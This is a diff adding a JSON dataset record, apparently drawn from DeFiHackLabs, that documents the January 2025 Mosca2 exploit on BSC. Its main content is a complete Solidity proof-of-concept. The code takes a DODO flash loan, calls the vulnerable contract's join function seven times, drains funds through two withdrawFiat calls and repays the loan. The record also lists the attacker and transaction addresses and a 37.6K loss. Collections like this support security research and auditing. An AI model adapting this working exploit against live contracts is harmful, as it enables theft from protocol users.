@@ -1,0 +1,23 @@
+{
+  "id": "defihack_20250101_mosca2",
+  "slug": "mosca2_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Mosca2",
+  "attack_date": "2025-01-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0xd8791f0c10b831b605c5d48959eb763b266940b9#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 37.6K\n// Attacker : https://bscscan.com/address/0xe763da20e25103da8e6afa84b6297f87de557419\n// Attack Contract : https://bscscan.com/address/0xedcfa34e275120e7d18edbbb0a6171d8ad3ccf54\n// Created Attack Contract: https://bscscan.com/address/0xeDcfA34E275120E7D18EDbbb0A6171d8ad3CCF54\n// Vulnerable Contract : https://bscscan.com/address/0xd8791f0c10b831b605c5d48959eb763b266940b9\n// Attack Tx : https://bscscan.com/tx/0xf13d281d4aa95f1aca457bd17f2531581b0ce918c90905d65934c9e67f6ae0ec\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xd8791f0c10b831b605c5d48959eb763b266940b9#code\n\n// @Analysis\n// Post-mortem : \n// Twitter Guy : \n// Hacking God : \npragma solidity ^0.8.0;\n\nimport \"../interface.sol\";\n\ninterface IDODO {\n    function flashLoan(\n        uint256 baseAmount,\n        uint256 quoteAmount,\n        address assetTo,\n        bytes calldata data\n    ) external;\n\n    function _BASE_TOKEN_() external view returns (address);\n}\n\ninterface IMosca {\n    function join(uint256 amount, uint256 _refCode, uint8 fiat, bool enterpriseJoin) external;\n    function withdrawFiat(uint256 amount, bool isFiat, uint8 fiatToWithdraw) external;\n}\n\ncontract Mosca2 is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 45_722_243;\n    address internal constant DPP = 0x6098A5638d8D7e9Ed2f952d35B2b67c34EC6B476;\n    address internal constant Mosca = 0xd8791F0C10B831B605C5D48959EB763B266940B9;\n    address internal constant BUSD = 0x55d398326f99059fF775485246999027B3197955;\n    address internal constant USDC = 0x8AC76a51cc950d9822D68b83fE1Ad97B32Cd580d;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(USDC);\n    }\n\n    function testExploit() public balanceLog {\n        uint256 baseAmount = 0;\n        uint256 quoteAmonut = 7_000_000_000_000_000_000_000;\n        address assetTo = address(this);\n        bytes memory data = abi.encode(\"0xdead\");\n        IDODO(DPP).flashLoan(baseAmount, quoteAmonut, assetTo, data);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        IERC20(BUSD).approve(Mosca, type(uint).max);\n        IERC20(USDC).approve(Mosca, type(uint).max);\n        for(uint256 i=0;i<7;i++) {\n            uint256 amount = 1_000_000_000_000_000_000_000;\n            uint256 _refCode = 0;\n            uint8 fiat = 1;\n            bool enterpriseJoin = false;\n            IMosca(Mosca).join(amount, _refCode, fiat, enterpriseJoin);\n        }\n\n        IMosca(Mosca).withdrawFiat(18_671_180_855_284_200_248_407, false, 1);\n        IMosca(Mosca).withdrawFiat(26_648_013_000_000_000_000_000, false, 0);\n\n        IERC20(BUSD).transfer(DPP, quoteAmount);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-01/Mosca2_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "37.6K"
+  }
+}
